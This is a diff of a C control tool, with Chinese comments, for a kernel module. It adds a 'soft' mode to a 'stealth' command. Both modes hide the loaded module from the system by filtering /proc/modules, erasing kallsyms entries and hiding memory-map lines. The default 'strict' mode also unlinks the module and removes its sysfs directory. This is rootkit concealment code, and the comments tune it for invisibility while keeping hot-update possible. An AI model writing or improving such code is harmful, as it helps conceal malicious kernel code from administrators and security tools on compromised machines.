@@ -1143,18 +1143,44 @@ static void cmd_autorevert(int argc, char **argv)
     j_end_err(errname_(rc), rc);
 }
 
-/* 一次性把五面痕迹都盖上：回链 + 重建 sysfs + modules 过滤 + kallsyms 抹除 + maps 行隐藏 */
+/* 五面痕迹。两种挡位：
+ *   stealth strict（默认，开机用）：摘链 + sysfs + modules 行过滤 + kallsyms + maps 行隐藏
+ *       → /proc/modules、/sys/module、/proc/kallsyms 三处全干净，代价是**摘链后 rmmod 找不到模块**，
+ *         一旦加载就再也没人能 ioctl，改配置只能重启。
+ *   stealth soft：不摘链，只 sysfs + modules 行过滤 + kallsyms + maps 行隐藏
+ *       → 若三处依然干净，则 rmmod 仍可用 ⇒ 改 bin + rmmod + 重跑即可热更新，不用重启。
+ * 用哪一档取决于实测：摘链到底是不是让 /proc/kallsyms 干净的必要条件 —— 本命令把选择权交给调用方，
+ * 由 tools\stealth_probe.ps1 用真机读数决定。 */
 static void cmd_stealth(int argc, char **argv)
 {
-    static const unsigned long seq[] = { 1, 15, 16, 12, 7 };
-    static const char *names[] = { "unlink", "sysfs", "modfilter", "ksym", "maphide" };
+    static const unsigned long seq_strict[] = { 1, 15, 16, 12, 7 };
+    /* soft **不碰 sysfs**：移掉 /sys/module 后 delete_module 会在
+     * kernfs_remove_by_name_ns 里崩机（本轮实测栈已验证）。保留 sysfs
+     * 则 rmmod 安全，代价是 /sys/module/<name> 可见。 */
+    static const unsigned long seq_soft[]   = { 16, 12, 7 };
+    static const char *names_strict[] = { "unlink", "sysfs", "modfilter", "ksym", "maphide" };
+    static const char *names_soft[]   = { "modfilter", "ksym", "maphide" };
+    const unsigned long *seq;
+    const char **names;
     long rc[5];
-    int i, bad = 0;
+    int n, i, bad = 0;
+    const char *mode = "strict";
+
+    if (argc >= 2 && streq_(argv[1], "soft")) mode = "soft";
+    if (argc >= 2 && !streq_(argv[1], "soft") && !streq_(argv[1], "strict")) {
+        j_begin("stealth");
+        g_fail = 1;
+        j_end_err("E_BADARGS", -1);
+        return;
+    }
+    seq   = streq_(mode, "soft") ? seq_soft   : seq_strict;
+    names = streq_(mode, "soft") ? names_soft : names_strict;
+    n     = streq_(mode, "soft") ? 3          : 5;
 
     j_begin("stealth");
-    (void)argc; (void)argv;
     if (g_mfd < 0) { g_fail = 1; j_end_err("E_NO_MODULE_FD", -1); return; }
-    for (i = 0; i < 5; i++) {
+    j_s("mode", mode);
+    for (i = 0; i < n; i++) {
         long arg = (seq[i] == 1) ? 1 : (seq[i] == 15 ? 1 : 0);
         rc[i] = sys_ioctl(g_mfd, MH_IO(seq[i]), (u64)arg);
         /* 15(sysfs)= -2 表示目录已不在；12(ksym) 在 kptr_restrict=2 下可能拿不到符号表，
@@ -1162,7 +1188,7 @@ static void cmd_stealth(int argc, char **argv)
         if (rc[i] < 0 && seq[i] != 15 && seq[i] != 12) bad = 1;
     }
     out_(1, ",\"steps\":[");
-    for (i = 0; i < 5; i++) {
+    for (i = 0; i < n; i++) {
         if (i) out_(1, ",");
         out_(1, "{\"name\":\"");
         out_(1, names[i]);
